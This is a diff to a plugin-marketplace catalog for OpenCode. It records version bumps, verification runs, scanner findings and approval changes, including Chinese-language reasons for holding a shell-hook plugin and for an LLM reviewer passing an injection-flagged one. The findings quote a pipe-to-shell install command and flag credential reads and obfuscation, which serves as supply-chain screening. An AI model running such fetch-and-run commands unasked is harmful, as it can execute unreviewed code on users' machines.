-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367801",
+          "verifiedAt": "2026-12-12T23:37:42.705Z",
+          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49041004247/job/150847424287",
           "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/opencode-oauth-0.9.0.log",
-          "logExcerpt": "--- errors ---\ntimestamp=2026-12-12T23:27:19.389Z level=WARN run=561feb31 message=\"failed to load plugin\" plugin.id=opencode-oauth cause=\"Cause([Die(SchemaError(Missing key\\n  at [\\\"provider\\\"]))])\" http.span=426 role=server\n--- stream tail ---\n2T23:27:19.823Z level=INFO run=561feb31 message=\"watcher stopped\" path=/tmp/verify-VS3cPG/u type=entries http.span=860 role=server\ntimestamp=2026-12-12T23:27:19.824Z level=INFO run=561feb31 message=\"watcher stopped\" path=/tmp/verify-VS3cPG/u/.config/opencode type=directory http.span=861 role=server\n\nserve reports the plugin failed to load",
+          "logExcerpt": "--- errors ---\ntimestamp=2026-12-12T23:37:46.462Z level=WARN run=ba933a51 message=\"failed to load plugin\" plugin.id=opencode-oauth cause=\"Cause([Die(SchemaError(Missing key\\n  at [\\\"provider\\\"]))])\" http.span=371 role=server\n--- stream tail ---\n2T23:37:46.786Z level=INFO run=ba933a51 message=\"watcher stopped\" path=/tmp/verify-yIVD2R/u type=entries http.span=695 role=server\ntimestamp=2026-12-12T23:37:46.786Z level=INFO run=ba933a51 message=\"watcher stopped\" path=/tmp/verify-yIVD2R/u/.config/opencode type=directory http.span=695 role=server\n\nserve reports the plugin failed to load",
           "integrity": "sha512-FfHMmhxlCC39xh/PpYB3Zk72+mSAEf9qOiGvZ694p5d+3yXWTjlY+dIGcYzvHdgvVcDDOpwKJ6sxw+GVJu+jKA==",
-          "retries": 2,
+          "retries": 3,
           "harnessGen": 6
         },
         "features": [
@@ -281672,8 +281453,8 @@
         "level": "install"
       },
       "compat": {},
-      "approval": "approved",
-      "approvalReason": "awaiting-review"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：升级 delta 自动复核判定有风险：新增了 beforeShellExecution 钩子，在每个 shell 命令执行前运行未审计的 zac_guard_cursor.py（其内容位于 56 个被省略文件内），且 failClosed:true 会在脚本失败时阻断命令——这是新的生命周期行为，但关键脚本内容无法审查。"
     },
     {
       "name": "mokhtarabadi/opencode-smart-compact",
@@ -284699,7 +284480,7 @@
         "id": "opencode-rag-plugin",
         "repo": "MrDoe/OpenCodeRAG",
         "repoId": 1252302865,
-        "version": "2.14.1"
+        "version": "2.14.2"
       },
       "description": {
         "en": "OpenCode plugin for local-first RAG-based semantic code search"
@@ -284720,9 +284501,9 @@
         "latest": "2.14.2"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "2.14.1",
-      "publishedAt": "2026-12-11T16:18:13.307Z",
-      "integrity": "sha512-IhsxPg3wRpdAHzLxOr6uetglpkOiCGbHDNuhlVQ5DGl90yi2Txlyb5qPWd/Evp4OT0Bcz69PUWiEL7iltSPd2g==",
+      "latestVersion": "2.14.2",
+      "publishedAt": "2026-12-12T21:20:21.745Z",
+      "integrity": "sha512-t7d+vrETL02f2uhxtOS9XDf5IvAwzVOF+uVM+NefFJO9XwXAJir+0J6H2lhF5iw+02fFScmTAEMW5fK2Ylkcag==",
       "metrics": {
         "stars": 76,
         "npmDownloads30d": null,
@@ -284731,7 +284512,7 @@
         "checkedAt": "2026-12-12T22:58:08.679Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-11T17:58:23.270Z",
+        "scannedAt": "2026-12-12T22:58:08.679Z",
         "rulesetVersion": "r14",
         "findings": [
           "child-process:package/dist/cli/browser.js — L4: import { spawn } from \"node:child_process\";",
@@ -284774,81 +284555,15 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-11T20:41:50.744Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48871307404/job/150288519388",
-        "integrity": "sha512-IhsxPg3wRpdAHzLxOr6uetglpkOiCGbHDNuhlVQ5DGl90yi2Txlyb5qPWd/Evp4OT0Bcz69PUWiEL7iltSPd2g==",
+        "verifiedAt": "2026-12-12T23:27:34.738Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367809",
+        "integrity": "sha512-t7d+vrETL02f2uhxtOS9XDf5IvAwzVOF+uVM+NefFJO9XwXAJir+0J6H2lhF5iw+02fFScmTAEMW5fK2Ylkcag==",
         "harnessGen": 6
       },
       "compat": {
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.10, @opentui/solid@>=0.5.10, @opencode/plugin@>=2.0.0, @opencode-ai/plugin@>=1.18.0"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "2.14.2",
-        "capabilities": {
-          "scannedAt": "2026-12-12T22:58:08.679Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "child-process:package/dist/cli/browser.js — L4: import { spawn } from \"node:child_process\";",
-            "child-process:package/dist/indexer/git-diff.js — L10: import { execFileSync } from \"node:child_process\";",
-            "network-call:package/dist/embedder/health.js — L384: response = await fetch(pullUrl, {",
-            "network-call:package/dist/embedder/http.js — L91: return await fetch(urlString, {",
-            "network-call:package/dist/web/ui/assets/index-DDZPYJ4D.js — L2: …e-origin`,t}function n(e){if(e.ep)return;e.ep=!0;let n=t(e);fetch(e.href,n)}})();function p(){let e=location.hash.slice(1)||`dashboard`,t=e.indexO…",
-            "network-call:package/dist/cli/ollama.js — L17: return \"Install it with: curl -fsSL https://ollama.com/install.sh | sh\";",
-            "child-process:package/dist/core/package-manager.js — L15: import { execSync } from \"node:child_process\";",
-            "child-process:package/dist/eval/run-branch-compare.js — L16: import { execSync } from \"node:child_process\";",
-            "child-process:package/dist/core/setup-runtime.js — L5: import { execSync } from \"node:child_process\";",
-            "network-call:package/dist/cli/commands/setup.js — L518: const response = await fetch(url, {",
-            "child-process:package/dist/cli/commands/setup.js — L3: import { execFileSync, execSync } from \"node:child_process\";",
-            "literal-ip:package/dist/tui.js — L588: …embeddingCfg.provider, embeddingCfg.model, \"ollama\", \"qwen2.5:3b:latest\"),",
-            "network-call:package/dist/core/version-check.js — L78: const response = await fetch(GITHUB_API_URL, {",
-            "child-process:package/dist/core/version-check.js — L10: import { execSync } from \"node:child_process\";",
-            "lifecycle-script:package/package.json — L53: \"postinstall\": \"node scripts/postinstall-setup.js\",",
-            "pack-script:package/package.json — L55: \"prepublishOnly\": \"npm run build\",",
-            "child-process:package/dist/core/package-manager.d.ts — L25: /** Command runner (defaults to `execSync` with utf-8 output). */",
-            "child-process:package/dist/core/version-check.d.ts — L33: /** Callable shape for the installer runner (a subset of execSync's signature). */",
-            "binary-blob:package/wasm/tree-sitter-containerfile.wasm",
-            "binary-blob:package/wasm/tree-sitter-dockerfile.wasm",
-            "binary-blob:package/wasm/tree-sitter-html.wasm",
-            "binary-blob:package/wasm/tree-sitter-json.wasm",
-            "binary-blob:package/wasm/tree-sitter-kotlin.wasm",
-            "binary-blob:package/wasm/tree-sitter-markdown.wasm",
-            "binary-blob:package/wasm/tree-sitter-sql.wasm",
-            "binary-blob:package/wasm/tree-sitter-swift.wasm",
-            "binary-blob:package/wasm/tree-sitter-toml.wasm",
-            "binary-blob:package/wasm/tree-sitter-xml.wasm",
-            "binary-blob:package/wasm/tree-sitter-yaml.wasm"
-          ],
-          "redFlags": [
-            "lifecycle-script:package/package.json — L53: \"postinstall\": \"node scripts/postinstall-setup.js\","
-          ],
-          "pluginModule": true,
-          "skillPayload": false
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-12T23:27:34.738Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367809",
-          "integrity": "sha512-t7d+vrETL02f2uhxtOS9XDf5IvAwzVOF+uVM+NefFJO9XwXAJir+0J6H2lhF5iw+02fFScmTAEMW5fK2Ylkcag==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {
-          "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.10, @opentui/solid@>=0.5.10, @opencode/plugin@>=2.0.0, @opencode-ai/plugin@>=1.18.0"
-        },
-        "contains": [
-          "plugin"
-        ],
-        "integrity": "sha512-t7d+vrETL02f2uhxtOS9XDf5IvAwzVOF+uVM+NefFJO9XwXAJir+0J6H2lhF5iw+02fFScmTAEMW5fK2Ylkcag==",
-        "publishedAt": "2026-12-12T21:20:21.745Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-12T22:58:08.679Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "@mrdrmccoy/xerj-opencode-plugin",
@@ -295165,11 +294880,11 @@
         "status": "failed",
         "level": "structure",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-12T23:27:25.197Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367752",
+        "verifiedAt": "2026-12-12T23:37:40.617Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49041004247/job/150847424298",
         "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/NeoMei_SuperWagie-067b6f9e57bf.log",
         "integrity": "067b6f9e57bff5084f9f372c1bdb6ee28ee69554",
-        "retries": 1,
+        "retries": 2,
         "harnessGen": 6
       },
       "compat": {
@@ -343541,7 +343256,7 @@
         "id": "@gitterm/opencode",
         "repo": "OpeOginni/gitterm",
         "repoId": 1105520441,
-        "version": "0.1.5"
+        "version": "0.2.0"
       },
       "description": {
         "en": "GitTerm for OpenCode: run builds, tests and previews in remote sandboxes, and move sessions to cloud workspaces with /cloud"
@@ -343563,9 +343278,9 @@
         "latest": "0.2.0"
       },
       "firstSeenAt": "2026-11-25T21:57:49.445Z",
-      "latestVersion": "0.1.5",
-      "publishedAt": "2026-12-12T02:49:09.918Z",
-      "integrity": "sha512-vNG2MBuFrreGjcMEuKhe/Iq7laOVfvLgEwr9njgB/AwuG4QB7q6Q15TL+Aa4gBrl+cxEA+hTItOAkYOAiGvnew==",
+      "latestVersion": "0.2.0",
+      "publishedAt": "2026-12-12T20:53:31.292Z",
+      "integrity": "sha512-Wi1HseE+zqILoaHJ69PYHLZrsrdxAyQVjfzDQVs7LbX35GcIrfhunNjesJw1uQXY4Igg4RN/IRR9m7ybwTdkYA==",
       "metrics": {
         "stars": 39,
         "npmDownloads30d": 1197,
@@ -343574,19 +343289,19 @@
         "checkedAt": "2026-12-12T22:58:08.679Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-12T03:06:16.535Z",
+        "scannedAt": "2026-12-12T22:58:08.679Z",
         "rulesetVersion": "r14",
         "findings": [
-          "network-call:package/dist/index.js — L10458: var http = __require(\"http\");",
-          "obfuscation:package/dist/index.js — L10077: var $EvalError = require_eval();",
+          "network-call:package/dist/index.js — L9853: var http = __require(\"http\");",
+          "obfuscation:package/dist/index.js — L9472: var $EvalError = require_eval();",
           "base64-blob:package/dist/index.js — L129000: const str2 = atob(src.replace(/[\\n\\r]/g, \"\"));",
-          "credential-read:package/dist/index.js — L384094: if (message.ssh !== undefined) {",
-          "child-process:package/dist/index.js — L33626: var spawn = __require(\"child_process\").spawn;",
+          "credential-read:package/dist/index.js — L384097: if (message.ssh !== undefined) {",
+          "child-process:package/dist/index.js — L69839: var { exec } = __require(\"child_process\");",
           "child-process:package/dist/tui.js — L17: import childProcess3 from \"child_process\";",
           "pack-script:package/package.json — L48: \"prepack\": \"bun run check-types && bun run build\""
         ],
         "redFlags": [
-          "credential-read:package/dist/index.js — L384094: if (message.ssh !== undefined) {"
+          "credential-read:package/dist/index.js — L384097: if (message.ssh !== undefined) {"
         ],
         "pluginModule": true,
         "skillPayload": false
@@ -343595,61 +343310,16 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-12T03:36:15.530Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48925881770/job/150476355860",
-        "integrity": "sha512-vNG2MBuFrreGjcMEuKhe/Iq7laOVfvLgEwr9njgB/AwuG4QB7q6Q15TL+Aa4gBrl+cxEA+hTItOAkYOAiGvnew==",
+        "verifiedAt": "2026-12-12T23:27:48.930Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367807",
+        "integrity": "sha512-Wi1HseE+zqILoaHJ69PYHLZrsrdxAyQVjfzDQVs7LbX35GcIrfhunNjesJw1uQXY4Igg4RN/IRR9m7ybwTdkYA==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "bun >=1.2.0",
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.8.0, @opentui/solid@>=0.8.0, @opencode/plugin@^2.3.0"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "0.2.0",
-        "capabilities": {
-          "scannedAt": "2026-12-12T22:58:08.679Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "network-call:package/dist/index.js — L9853: var http = __require(\"http\");",
-            "obfuscation:package/dist/index.js — L9472: var $EvalError = require_eval();",
-            "base64-blob:package/dist/index.js — L129000: const str2 = atob(src.replace(/[\\n\\r]/g, \"\"));",
-            "credential-read:package/dist/index.js — L384097: if (message.ssh !== undefined) {",
-            "child-process:package/dist/index.js — L69839: var { exec } = __require(\"child_process\");",
-            "child-process:package/dist/tui.js — L17: import childProcess3 from \"child_process\";",
-            "pack-script:package/package.json — L48: \"prepack\": \"bun run check-types && bun run build\""
-          ],
-          "redFlags": [
-            "credential-read:package/dist/index.js — L384097: if (message.ssh !== undefined) {"
-          ],
-          "pluginModule": true,
-          "skillPayload": false
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-12T23:27:48.930Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49040113079/job/150844367807",
-          "integrity": "sha512-Wi1HseE+zqILoaHJ69PYHLZrsrdxAyQVjfzDQVs7LbX35GcIrfhunNjesJw1uQXY4Igg4RN/IRR9m7ybwTdkYA==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {
-          "engines": "bun >=1.2.0",
-          "peer": "solid-js@>=1.9.0, @opentui/core@>=0.8.0, @opentui/solid@>=0.8.0, @opencode/plugin@^2.3.0"
-        },
-        "contains": [
-          "plugin"
-        ],
-        "integrity": "sha512-Wi1HseE+zqILoaHJ69PYHLZrsrdxAyQVjfzDQVs7LbX35GcIrfhunNjesJw1uQXY4Igg4RN/IRR9m7ybwTdkYA==",
-        "publishedAt": "2026-12-12T20:53:31.292Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-12T22:58:08.679Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "oc-auto-perms",
@@ -355264,7 +354934,7 @@
         "peer": "effect@^4.1.0, @opencode/plugin@^2.4.5"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "L0.5 命中注入信号（score 0.812 ≥ 0.662，块 flagctx:src/cli-host.ts）；LLM 判 pass：扫描器报告0个红旗，6项发现均指向包的声明功能（通过记录在案的端点读取用量遥测、通过只读接口且argv数组运行CLI），未见任何证据显示密钥被发送至无关目的地、攻击者控制的注入到达 shell，或存在混淆。"
     },
     {
       "name": "@pixelqubed/opencode-wide-mode",
